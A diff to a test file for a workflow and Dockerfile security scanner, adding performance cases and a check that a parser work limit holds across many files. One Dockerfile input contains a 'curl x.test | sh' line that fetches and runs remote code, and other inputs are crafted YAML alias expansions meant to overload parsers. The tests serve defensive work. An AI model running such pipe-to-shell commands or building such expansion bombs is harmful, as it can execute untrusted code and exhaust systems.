@@ -50,6 +50,8 @@ const LARGE_INPUTS = {
   'one list of labels for many jobs': [W, `x: &x [${lines('a, ')}]\n${JOBS}${numbered((i) => `  j${i}: {runs-on: *x, steps: [{run: a}]}\n`, HALF / 45)}`],
   'many alternatives with many properties': [W, `${RUN}\${{ (${lines('a||')}a)${lines('.b')} }}\n`],
   'shorter alternatives with properties': [W, `${RUN}${lines(`\${{ (${lines('a||', 9000)}a)${lines('.b', 9000)} }} `)}\n`],
+  'a long here-document': ['Dockerfile', `FROM a\nRUN <<E\ncurl x.test | sh\n${'\n'.repeat(HALF)}E\n`],
+  'one long blank shell for many steps': [W, `x: &x "${lines(' ')}"\n${HEAD}${lines('      - {run: a, shell: *x}\n', 40_000)}`],
   'one env for many steps': [W, `${MANY_NAMES}${HEAD}${lines('      - {run: a, env: *x}\n')}`, true],
   'one with for many steps': [W, `${MANY_NAMES}${HEAD}${lines('      - {uses: a, with: *x}\n')}`, true],
   'one env for many jobs': [W, `${MANY_NAMES}${JOBS}${numbered((i) => `  j${i}: {env: *x, steps: [{run: a}]}\n`, HALF / 45)}`, true],
@@ -88,6 +90,19 @@ function staysFast(name, [file, text, limited = false]) {
   });
 }
 for (const [name, input] of [...Object.entries(INPUTS), ...Object.entries(LARGE_INPUTS)]) staysFast(name, input);
+
+test('many files that each stay below the limit are limited together', async (t) => {
+  const env = `x: &x {${numbered((i) => `A${i}: 1, `, 1000)}}\n`;
+  const crafted = `${env}${HEAD}${'      - {run: a, env: *x}\n'.repeat(70)}`;
+  const tree = Object.fromEntries(Array.from({ length: 40 }, (_, index) => [`.github/workflows/a${index}.yml`, `${crafted}# ${index}\n`]));
+  const single = await scanTree(t, { [W]: crafted });
+  assert.equal(single.complete, true);
+  const result = await scanTree(t, { ...tree, '.github/workflows/z.yml': 'on: push\npermissions: write-all\njobs: {a: {steps: [{run: a}]}}\n' });
+  assert.equal(result.complete, false);
+  assert.ok(result.incomplete.every((entry) => entry.code === 'workflow-parser-work-limit'));
+  // A file that repeats nothing is still read in full.
+  assert.deepEqual(result.findings.filter((finding) => finding.ruleId === 'actions/write-all-permissions').map((finding) => finding.file), ['.github/workflows/z.yml']);
+});
 
 test('ordinary use of aliases stays far below the limits', async (t) => {
   const env = `x: &env {${numbered((i) => `NAME_${i}: "value ${i}", `, 40)}}\n`;
